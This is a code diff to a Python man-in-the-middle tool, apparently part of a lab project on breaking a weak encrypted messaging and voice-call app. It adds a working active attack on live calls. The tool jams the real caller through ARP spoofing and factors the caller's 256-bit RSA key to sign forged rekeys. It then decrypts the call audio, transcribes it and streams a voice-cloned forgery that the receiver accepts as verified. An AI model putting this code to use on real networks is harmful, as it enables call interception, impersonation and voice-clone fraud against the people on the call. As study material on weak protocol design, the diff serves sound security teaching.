@@ -38,6 +38,7 @@ import crypto_layers as cl
 import factoring
 import live_call
 import net
+import stt
 import voice_mimic
 from peer_core import safe_name
 
@@ -106,7 +107,11 @@ class MitmChannel:
             port, self._on_frame, on_error=lambda exc: self.log(f"Channel error: {exc}", "warn"),
             addr="", on_chunk=self._on_chunk)
         self._arp = None                     # ArpSpoofer, for a hotspot that drops broadcast
-        self.call = CallInterceptor(self, call_autoplay)   # passive live-call interception (3.2 Phase B)
+        self.call = CallInterceptor(self, call_autoplay)   # passive live-call interception (3.2 Phase B1)
+        self.call_block = False              # jam the real live call (3.2 Phase B2, in-path via ARP)
+        self._forger = None                  # CallForger, while actively forging the live call
+        self._forge_stop = None
+        self._forge_worker = None
 
     @property
     def port(self) -> int:
@@ -121,7 +126,8 @@ class MitmChannel:
         self._arp = arp_spoof.ArpSpoofer(sender_ip, receiver_ip, self.listener.port,
                                          on_payload=self.listener.inject, log=self.log,
                                          is_blocking=lambda: self.block_enabled,
-                                         call_port=net.CALL_PORT, on_call_payload=self.call.inject)
+                                         call_port=net.CALL_PORT, on_call_payload=self.call.inject,
+                                         call_is_blocking=lambda: self.call_block)
         self._arp.start()
         self.receiver_ip = receiver_ip       # so forge/tamper also unicast there
 
@@ -147,6 +153,7 @@ class MitmChannel:
                  f"{net.CALL_PORT}  (my IPs: {', '.join(net.all_ipv4())})", "ok")
 
     def stop(self) -> None:
+        self.stop_forge_live()
         self.stop_arp_spoof()
         self.listener.stop()
         self.call.stop()
@@ -517,23 +524,112 @@ class MitmChannel:
         icpt = self.intercepts[index]
         if icpt.mode != "full":
             raise RuntimeError("a full-mode message is required to factor the sender's RSA")
-        sender = safe_name(icpt.header.get("from", ""))
         ip = str(icpt.header.get("src_ip") or icpt.src or "").strip()
-        self.log(f"Fetching '{sender}'s public key from {ip} to factor it (impersonation attack) ...",
+        return self.factor_sender_key_ip(ip, icpt.header.get("from", ""))
+
+    def factor_sender_key_ip(self, ip: str, name: str) -> str:
+        """Factor the SENDER's 256-bit RSA (public key fetched from `ip`, where pubkey_request is open)
+        to rebuild their PRIVATE key, so the MITM can sign AS the sender and the receiver accepts the
+        forgery as VERIFIED. Shared by the message forge (factor_sender_key) and the live-call forge
+        (B2, which has an IP but no message index). Returns the sender's safe name."""
+        sender = safe_name(name)
+        self.log(f"Fetching '{name}'s public key from {ip} to factor it (impersonation attack) ...",
                  "step")
         pub = self._fetch_pubkey(ip)
-        self.log(f"  Got '{sender}'s {int(pub.n).bit_length()}-bit key. Factoring with yafu - a "
-                 f"256-bit key falls in seconds ...", "step")
-        priv = self._factor_private(pub)
-        self._sender_keys[sender] = priv
-        self.log(f"  FACTORED '{sender}'s key and rebuilt their PRIVATE key. Forgeries are now SIGNED "
-                 f"AS '{sender}', so the receiver accepts them as genuine (VERIFIED), not TAMPERED.",
-                 "bad")
+        self.log(f"  Got '{name}'s {int(pub.n).bit_length()}-bit key. Factoring with yafu - a 256-bit "
+                 f"key falls in seconds ...", "step")
+        self._sender_keys[sender] = self._factor_private(pub)
+        self.log(f"  FACTORED '{name}'s key - forgeries are now SIGNED AS '{name}', so the receiver "
+                 f"accepts them as genuine (VERIFIED), not TAMPERED.", "bad")
         return sender
 
     def can_impersonate(self, sender: str) -> bool:
         """True once the sender's private key has been factored (forgeries will VERIFY)."""
         return safe_name(sender) in self._sender_keys
+
+    # ---------------------------------------- live-call active attack (3.2 B2)
+    def forging(self) -> bool:
+        return self._forger is not None
+
+    def start_forge_live(self, sender_ip: str = "", sender_name: str = "") -> str:
+        """Active attack: jam the real sender's live call and stream a forgery in the sender's voice,
+        re-voicing the sender's OWN decrypted words. Needs the RECEIVER's key factored (so the call can
+        be read + transcribed - 'Factor receiver RSA & listen' first) and the SENDER's key factored (to
+        sign the rekeys as the sender). Returns the impersonated sender name.
+
+        This is a DELAYED re-voicing, not a real-time swap: decrypt -> buffer a few seconds -> STT ->
+        clone -> stream, so the forged call lags the real one."""
+        if not self.call.broken:
+            raise RuntimeError("Factor the receiver's RSA & listen first, so I can decrypt and "
+                               "re-voice the call.")
+        name = safe_name(sender_name or self.call.sender_name)
+        ip = (sender_ip or self.call.sender_src or "").strip()
+        if not name:
+            raise RuntimeError("no live-call sender known yet")
+        if name not in self._sender_keys:
+            if not ip:
+                raise RuntimeError("need the sender's IP to factor their key for impersonation")
+            self.factor_sender_key_ip(ip, name)
+        receiver_pub = self._fetch_receiver_pubkey()
+        self._forger = CallForger(name, self._sender_keys[name], receiver_pub,
+                                  receiver_ip=self.receiver_ip, broadcast_addr=self.broadcast_addr,
+                                  log=self.log)
+        self._forger.start()
+        self.call_block = True                # drop the real sender's call frames (ARP in-path jam)
+        self._forge_stop = threading.Event()
+        self._forge_worker = threading.Thread(target=self._revoice_loop, daemon=True)
+        self._forge_worker.start()
+        self.log(f"FORGING the live call as '{name}': re-voicing {name}'s own words in a clone while "
+                 f"the real sender is jammed. The receiver hears only this, marked VERIFIED.", "bad")
+        return name
+
+    def stop_forge_live(self) -> None:
+        self.call_block = False
+        if self._forge_stop is not None:
+            self._forge_stop.set()
+        if self._forger is not None:
+            self._forger.stop()
+            self._forger = None
+        self.log("Stopped forging the live call; the real sender is no longer jammed.", "info")
+
+    def _revoice_loop(self) -> None:
+        seg_bytes = int(4.0 * audio_io.CALL_RATE) * 2      # re-voice in ~4 s segments (16 kHz int16)
+        buf = b""
+        while self._forge_stop is not None and not self._forge_stop.is_set():
+            new = self.call.drain_pcm()                    # decrypted real audio since last read
+            if new:
+                buf += new
+                try:                                       # learn the clone FROM the live call (3.6)
+                    self.add_voice_reference(self._forger.sender_name,
+                                             audio_io.pcm_to_wav(new, audio_io.CALL_RATE))
+                except Exception:
+                    pass
+            if len(buf) >= seg_bytes:
+                seg, buf = buf[:seg_bytes], buf[seg_bytes:]
+                self._revoice_segment(seg)
+            else:
+                self._forge_stop.wait(0.3)
+        if buf:
+            self._revoice_segment(buf)
+
+    def _revoice_segment(self, pcm: bytes) -> None:
+        if self._forger is None or len(pcm) < audio_io.FRAME_BYTES:
+            return
+        try:
+            text = stt.transcribe(audio_io.pcm_to_wav(pcm, audio_io.CALL_RATE)).strip()
+        except Exception as exc:
+            self.log(f"Re-voice STT failed: {exc}", "warn")
+            return
+        if not text:
+            return
+        self.log(f"Re-voice: heard '{text[:48]}' - cloning in '{self._forger.sender_name}'s voice ...",
+                 "bad")
+        try:
+            fake = voice_mimic.mimic(text, reference_wav=self.reference_for(self._forger.sender_name),
+                                     log=self.log)
+            self._forger.stream_clip(fake)
+        except Exception as exc:
+            self.log(f"Re-voice clone/stream failed: {exc}", "warn")
 
 
 class CallInterceptor:
@@ -556,7 +652,9 @@ class CallInterceptor:
         self._keys: dict[int, tuple] = {}         # epoch -> (des, aes, mac) once factored
         self._receiver_priv = None                # receiver private key, after factoring
         self._pcm: list[bytes] = []               # decrypted audio in arrival order, for saving
+        self._drained = 0                         # how many _pcm frames the re-voice driver has read
         self.sender_name = ""
+        self.sender_src = ""                      # the sender's IP, seen on the call frames (for B2)
         self.epoch = 0
         self.seen = 0                             # audio frames observed on the channel
         self.decoded = 0                          # audio frames actually decrypted (after the break)
@@ -585,6 +683,8 @@ class CallInterceptor:
 
     def _on_datagram(self, data: bytes, src) -> None:
         parsed = live_call.parse_voice(data)
+        if parsed is not None and src:
+            self.sender_src = src[0]              # remember the caller's IP (to factor its key in B2)
         if parsed is None:
             return
         ftype, epoch, seq, body = parsed
@@ -647,6 +747,13 @@ class CallInterceptor:
                       f"'{self.sender_name}' is now wide open and playing.", "bad")
         return self.sender_name
 
+    def drain_pcm(self) -> bytes:
+        """Return decrypted audio captured since the last call (for the B2 re-voice driver), and
+        advance the cursor. Empty bytes if nothing new."""
+        new = self._pcm[self._drained:]
+        self._drained = len(self._pcm)
+        return b"".join(new)
+
     def save_wav(self, path) -> int:
         """Write the decrypted audio captured so far as a WAV. Returns the number of frames saved."""
         with open(path, "wb") as f:
@@ -656,3 +763,75 @@ class CallInterceptor:
     def status(self) -> dict:
         return {"live": self.live, "broken": self.broken, "sender": self.sender_name,
                 "epoch": self.epoch, "seen": self.seen, "decoded": self.decoded}
+
+
+class CallForger:
+    """Streams a forged live call AS the sender (3.2 Phase B2): periodic rekeys signed with the
+    sender's FACTORED private key - so the receiver verifies them against the pinned key and accepts
+    the call as genuine (VERIFIED) - plus CTR-encrypted frames. Audio is fed in via stream_clip by the
+    re-voice driver, not captured from a mic. Mirrors live_call.CallSender, but the keys come from
+    factoring and the audio is supplied."""
+
+    def __init__(self, sender_name: str, sender_priv, receiver_pub, receiver_ip: str = "",
+                 broadcast_addr: str = "255.255.255.255", log=None):
+        self.sender_name = safe_name(sender_name)
+        self.sender_priv = sender_priv
+        self.receiver_pub = receiver_pub
+        self.log = log or (lambda m, lvl="info": None)
+        self._unicast = [receiver_ip] if receiver_ip else []
+        self._sender = net.DatagramSender(net.CALL_PORT, broadcast_addr)
+        self._lock = threading.Lock()
+        self._stop = threading.Event()
+        self._timer = None
+        self.epoch = 0
+        self.seq = 0
+        self._keys = None
+        self.clips = 0
+
+    def start(self) -> None:
+        self._roll_epoch()                       # first signed rekey before any audio
+        self._timer = threading.Thread(target=self._rekey_loop, daemon=True)
+        self._timer.start()
+
+    def stop(self) -> None:
+        self._stop.set()
+        self._sender.close()
+
+    def _roll_epoch(self) -> None:
+        des, aes = cl.new_session_keys()
+        mac = cl.derive_mac_key(des, aes)
+        epoch = self.epoch + 1
+        wrapped, sig = cl.seal_rekey(self.receiver_pub, self.sender_priv, des, aes, epoch)
+        body = live_call.pack_rekey_body(wrapped, sig, self.sender_name)
+        self._sender.send(live_call.pack_voice(live_call.TYPE_REKEY, epoch, 0, body),
+                          unicast=self._unicast)
+        with self._lock:
+            self.epoch, self._keys = epoch, (des, aes, mac)
+
+    def _rekey_loop(self) -> None:
+        while not self._stop.wait(live_call.REKEY_SECONDS):
+            try:
+                self._roll_epoch()
+            except Exception as exc:
+                self.log(f"Forge rekey failed: {exc}", "warn")
+
+    def stream_clip(self, wav: bytes) -> None:
+        """Frame a cloned WAV (any rate) and stream it as the current epoch's audio, paced at the frame
+        rate so it plays at natural speed on the receiver."""
+        arr, _rate = audio_io.wav_to_array(audio_io.concat_wavs([wav], audio_io.CALL_RATE))
+        pcm = arr.reshape(-1).tobytes()
+        fb = audio_io.FRAME_BYTES
+        for i in range(0, len(pcm) - fb + 1, fb):
+            if self._stop.is_set():
+                return
+            with self._lock:
+                if self._keys is None:
+                    return
+                des, aes, mac = self._keys
+                epoch, seq = self.epoch, self.seq
+                self.seq += 1
+            enc = cl.encrypt_frame(des, aes, mac, epoch, seq, pcm[i:i + fb])
+            self._sender.send(live_call.pack_voice(live_call.TYPE_AUDIO, epoch, seq, enc),
+                              unicast=self._unicast)
+            time.sleep(audio_io.FRAME_MS / 1000.0)
+        self.clips += 1
